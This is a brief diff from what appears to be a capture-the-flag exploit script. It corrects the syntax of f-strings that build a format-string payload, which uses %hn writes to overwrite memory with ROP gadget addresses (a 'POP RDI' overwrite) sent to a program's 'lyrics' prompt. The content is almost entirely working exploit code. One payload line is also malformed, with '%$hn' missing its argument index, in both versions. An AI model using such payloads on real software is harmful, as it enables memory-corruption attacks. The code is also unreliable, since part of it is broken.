@@ -1134,10 +1134,10 @@ p.sendlineafter(b'lyrics: ', payload)
 ### POP RDI OVERWRITE
 
 payload = b'A\n'
-payload += f'%{[order1[0]-12)%0x10000}c%16$hn'.encode()
-payload += f'%{([order1[1]-[order1[0]}c%17$hn'.encode()
-payload += f'%{([order1[2]-[order1[1]}c%$hn'.encode()
-payload += f'%{([order1[3]-[order1[2]}c%19$hn'.encode()
+payload += f'%{(order1[0]-12)%0x10000}c%16$hn'.encode()
+payload += f'%{order1[1]-order1[0]}c%17$hn'.encode()
+payload += f'%{order1[2]-order1[1]}c%$hn'.encode()
+payload += f'%{order1[3]-order1[2]}c%19$hn'.encode()
 payload = payload.ljust(64, b'\x00')
 payload += p64(package1[order1[0]])
 payload += p64(package1[order1[1]])
